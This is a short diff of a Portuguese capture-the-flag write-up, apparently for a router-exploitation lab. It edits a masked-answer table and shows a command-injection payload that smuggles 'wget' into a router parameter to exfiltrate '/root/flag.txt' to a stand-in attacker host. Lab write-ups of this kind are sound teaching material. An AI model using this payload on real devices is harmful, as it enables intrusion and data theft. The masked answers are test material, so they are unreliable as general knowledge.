@@ -31,13 +31,11 @@ set_sta_enrollee_pin=wget+http://<KALI_IP>:8080/$(cat+/root/flag.txt)
 
 A resposta HTTP do roteador pode não mostrar a saída do comando; leia a linha `GET` recebida no servidor da Kali. Decodifique a URL se necessário e copie exatamente o valor da flag.
 
-Resposta: `THM{EXF...}`
-
 ## Perguntas e respostas mascaradas
 
-| # | Pergunta | Resposta mascarada |
-| --- | --- | --- |
-| 1 | What is the flag? | `THM{EXF...}` |
+| Tarefa | # | Pergunta | Resposta mascarada |
+| --- | --- | --- | --- |
+| - | 1 | What is the flag? | `THM{EXF...}` |
 
 ## Arquivos auxiliares
 
